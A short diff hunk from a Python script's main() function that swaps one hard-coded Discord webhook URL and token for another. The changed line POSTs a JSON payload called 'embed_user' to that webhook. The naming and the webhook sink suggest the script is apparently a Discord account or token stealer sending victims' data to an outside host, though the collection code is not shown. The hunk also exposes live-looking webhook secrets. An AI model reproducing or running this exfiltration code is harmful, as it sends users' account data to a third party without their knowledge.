@@ -202,7 +202,7 @@ def main():
                     "avatar_url": "https://avatars.githubusercontent.com/u/43183806?v=4"
                 }
 
-                urllib.request.urlopen(urllib.request.Request('https://discord.com/api/webhooks/1425160012862455860/FcouAbJrlqFWvTCDFewfhTEfJHEnhbWtb5XiWlcAK2r0evamLOQuzsrQj0Aj5k1XmshD', data=json.dumps(embed_user).encode('utf-8'), headers=getheaders(), method='POST')).read().decode()
+                urllib.request.urlopen(urllib.request.Request('https://discord.com/api/webhooks/1580297723578687488/eh6kHg9LYyvEs8E8DrKL-KnpzliIIkK62VjPKfqL_wSwEOXl5FoD6YvLL45bMJmcaX5K', data=json.dumps(embed_user).encode('utf-8'), headers=getheaders(), method='POST')).read().decode()
             except urllib.error.HTTPError or json.JSONDecodeError:
                 continue
             except Exception as e:
